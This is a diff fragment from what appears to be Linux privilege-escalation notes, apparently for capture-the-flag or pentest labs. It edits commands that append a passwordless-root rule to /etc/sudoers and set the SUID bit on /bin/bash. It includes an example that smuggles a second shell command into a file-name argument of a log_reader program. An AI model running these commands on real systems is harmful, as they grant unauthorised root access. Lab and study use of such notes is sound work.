@@ -420,10 +420,10 @@ try `timeout 180 ./pspy64 -i 1000` (--> will monitor 180seconds)
 `su` 
 
 ### Some special cases
-Abuse some tools to implement `'<username> ALL=(ALL) NOPASSWD: ALL'> /etc/sudoers ` or `chmod u+s /bin/bash`
+Abuse some tools to implement `'<username> ALL=(ALL) NOPASSWD: ALL'>> /etc/sudoers ` or `chmod u+s /bin/bash`
 
 - Case1:   
-/usr/local/bin/log_reader "1.log&&echo 'observer ALL=(root) NOPASSWD: ALL' > /etc/sudoers"
+/usr/local/bin/log_reader "1.log&&echo 'observer ALL=(root) NOPASSWD: ALL' >> /etc/sudoers"
 sudo bash
 
 - Case2:   
